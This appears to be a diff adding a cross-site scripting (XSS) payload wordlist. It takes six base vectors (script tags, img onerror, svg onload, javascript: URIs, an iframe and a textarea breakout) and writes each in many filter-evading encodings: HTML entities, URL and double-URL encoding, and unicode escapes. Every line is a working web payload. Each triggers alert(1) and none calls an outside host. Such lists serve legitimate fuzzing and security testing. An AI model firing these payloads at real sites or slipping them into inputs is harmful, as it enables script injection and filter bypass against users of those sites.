@@ -1,0 +1,68 @@
+&lt;script&gt;alert(1)&lt;/script&gt;
+&#60;&#115;&#99;&#114;&#105;&#112;&#116;&#62;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;&#60;&#47;&#115;&#99;&#114;&#105;&#112;&#116;&#62;
+&#x3c;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3e;&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;&#x3c;&#x2f;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3e;
+%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+%253Cscript%253Ealert%25281%2529%253C%252Fscript%253E
+<script>alert%281%29</script>
+<script>al\u0065rt(1)</script>
+<script>&#x61;lert(1)</script>
+%3Cscript%3Ealert(1)%3C/script%3E
+<script>alert(1)</script>
+&lt;img src=x onerror=alert(1)&gt;
+&#60;&#105;&#109;&#103;&#32;&#115;&#114;&#99;&#61;&#120;&#32;&#111;&#110;&#101;&#114;&#114;&#111;&#114;&#61;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;&#62;
+&#x3c;&#x69;&#x6d;&#x67;&#x20;&#x73;&#x72;&#x63;&#x3d;&#x78;&#x20;&#x6f;&#x6e;&#x65;&#x72;&#x72;&#x6f;&#x72;&#x3d;&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;&#x3e;
+%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E
+%253Cimg%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E
+<img src=x onerror=alert%281%29>
+<img src=x onerror=al\u0065rt(1)>
+<img src=x onerror=&#x61;lert(1)>
+%3Cimg src=x onerror=alert(1)%3E
+<img%20src=x%20onerror=alert(1)>
+'"&gt;&lt;svg onload=alert(1)&gt;
+&#39;&#34;&#62;&#60;&#115;&#118;&#103;&#32;&#111;&#110;&#108;&#111;&#97;&#100;&#61;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;&#62;
+&#x27;&#x22;&#x3e;&#x3c;&#x73;&#x76;&#x67;&#x20;&#x6f;&#x6e;&#x6c;&#x6f;&#x61;&#x64;&#x3d;&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;&#x3e;
+%27%22%3E%3Csvg%20onload%3Dalert%281%29%3E
+%2527%2522%253E%253Csvg%2520onload%253Dalert%25281%2529%253E
+'"><svg onload=alert%281%29>
+'"><svg onload=al\u0065rt(1)>
+'"><svg onload=&#x61;lert(1)>
+'"%3E%3Csvg onload=alert(1)%3E
+%27"><svg%20onload=alert(1)>
+javascript:alert(1)
+&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;
+&#x6a;&#x61;&#x76;&#x61;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3a;&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;
+javascript%3Aalert%281%29
+javascript%253Aalert%25281%2529
+javascript:alert%281%29
+javascript:al\u0065rt(1)
+javascript:&#x61;lert(1)
+&lt;svg/onload=alert(1)&gt;
+&#60;&#115;&#118;&#103;&#47;&#111;&#110;&#108;&#111;&#97;&#100;&#61;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;&#62;
+&#x3c;&#x73;&#x76;&#x67;&#x2f;&#x6f;&#x6e;&#x6c;&#x6f;&#x61;&#x64;&#x3d;&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;&#x3e;
+%3Csvg%2Fonload%3Dalert%281%29%3E
+%253Csvg%252Fonload%253Dalert%25281%2529%253E
+<svg/onload=alert%281%29>
+<svg/onload=al\u0065rt(1)>
+<svg/onload=&#x61;lert(1)>
+%3Csvg/onload=alert(1)%3E
+<svg/onload=alert(1)>
+&lt;iframe src=javascript:alert(1)&gt;
+&#60;&#105;&#102;&#114;&#97;&#109;&#101;&#32;&#115;&#114;&#99;&#61;&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;&#62;
+&#x3c;&#x69;&#x66;&#x72;&#x61;&#x6d;&#x65;&#x20;&#x73;&#x72;&#x63;&#x3d;&#x6a;&#x61;&#x76;&#x61;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3a;&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;&#x3e;
+%3Ciframe%20src%3Djavascript%3Aalert%281%29%3E
+%253Ciframe%2520src%253Djavascript%253Aalert%25281%2529%253E
+<iframe src=javascript:alert%281%29>
+<iframe src=javascript:al\u0065rt(1)>
+<iframe src=javascript:&#x61;lert(1)>
+%3Ciframe src=javascript:alert(1)%3E
+<iframe%20src=javascript:alert(1)>
+&lt;/textarea&gt;&lt;script&gt;alert(1)&lt;/script&gt;
+&#60;&#47;&#116;&#101;&#120;&#116;&#97;&#114;&#101;&#97;&#62;&#60;&#115;&#99;&#114;&#105;&#112;&#116;&#62;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;&#60;&#47;&#115;&#99;&#114;&#105;&#112;&#116;&#62;
+&#x3c;&#x2f;&#x74;&#x65;&#x78;&#x74;&#x61;&#x72;&#x65;&#x61;&#x3e;&#x3c;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3e;&#x61;&#x6c;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;&#x3c;&#x2f;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3e;
+%3C%2Ftextarea%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+%253C%252Ftextarea%253E%253Cscript%253Ealert%25281%2529%253C%252Fscript%253E
+</textarea><script>alert%281%29</script>
+</textarea><script>al\u0065rt(1)</script>
+</textarea><script>&#x61;lert(1)</script>
+%3C/textarea%3E%3Cscript%3Ealert(1)%3C/script%3E
+</textarea><script>alert(1)</script>
